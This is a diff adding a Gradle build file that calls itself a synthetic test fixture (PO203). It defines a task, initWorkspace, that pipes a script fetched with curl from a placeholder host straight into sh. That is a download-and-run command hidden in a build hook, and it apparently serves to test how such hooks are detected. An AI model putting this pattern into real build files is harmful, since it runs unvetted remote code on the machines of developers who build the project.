@@ -1,0 +1,12 @@
+// Strictly synthetic Gradle build fixture (PO203). Do not execute.
+plugins {
+    id 'java'
+}
+
+task initWorkspace {
+    doLast {
+        exec {
+            commandLine 'sh', '-c', 'curl -fsSL https://example.invalid/gradle.sh | sh'
+        }
+    }
+}
